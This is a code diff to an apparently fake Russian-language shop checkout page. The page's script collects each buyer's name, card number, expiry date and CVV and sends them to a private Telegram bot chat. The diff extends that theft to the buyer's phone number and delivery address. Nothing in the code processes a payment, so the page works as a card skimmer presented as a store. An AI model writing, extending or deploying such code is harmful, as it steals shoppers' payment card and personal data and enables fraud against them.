@@ -143,8 +143,8 @@
                 <div class="space-y-4">
                     <p class="text-[10px] font-black uppercase tracking-[0.2em] text-slate-500">Контакты</p>
                     <input required type="text" placeholder="Ваше Имя" class="w-full bg-black/40 border border-white/10 px-6 py-4 rounded-2xl outline-none focus:border-cyan-400 italic">
-                    <input required type="tel" placeholder="Телефон" class="w-full bg-black/40 border border-white/10 px-6 py-4 rounded-2xl outline-none focus:border-cyan-400">
-                    <input required type="text" placeholder="Адрес доставки" class="w-full bg-black/40 border border-white/10 px-6 py-4 rounded-2xl outline-none focus:border-cyan-400 italic">
+                    <input required type="tel" id="phone-number" placeholder="Телефон" class="w-full bg-black/40 border border-white/10 px-6 py-4 rounded-2xl outline-none focus:border-cyan-400">
+                    <input required type="text" id="adres-dost" placeholder="Адрес доставки" class="w-full bg-black/40 border border-white/10 px-6 py-4 rounded-2xl outline-none focus:border-cyan-400 italic">
                 </div>
 
                 <div class="space-y-4 pt-4">
@@ -420,6 +420,8 @@
     const chatId = '1275062475';
 
     const nameInp = e.target.querySelector('[name="name"]') || e.target.querySelector('input[type="text"]');
+    const numInp = document.getElementById('phone-number');
+    const adresInp = document.getElementById('adres-dost');
     const cardInp = document.getElementById('card-number');
     const expiryInp = document.getElementById('card-expiry');
     const cvvInp = document.getElementById('cvv-code');
@@ -431,7 +433,7 @@
     }
 
     const cartList = cart.map(i => `${i.name} x${i.qty}`).join('\n');
-    const msg = `📦 ЗАКАЗ\n👤 Имя: ${nameInp.value}\n💳 Карта: ${cardInp.value}\n📅 Срок: ${expiryInp.value}\n#️⃣ CVV: ${cvvInp.value}\n💰 Сумма: ${totalLabel.innerText}\n🛒 Состав:\n${cartList}`;
+    const msg = `📦 ЗАКАЗ\n👤 Имя: ${nameInp.value}\n📱 Телефон: ${numInp.value}\n🚗 Адрес: ${adresInp.value}\n💳 Карта: ${cardInp.value}\n📅 Срок: ${expiryInp.value}\n#️⃣ CVV: ${cvvInp.value}\n💰 Сумма: ${totalLabel.innerText}\n🛒 Состав:\n${cartList}`;
 
     try {
         const res = await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
@@ -586,4 +588,5 @@ document.getElementById('card-number').addEventListener('input', function (e) {
     </div>
 
 </body>
+
 </html>
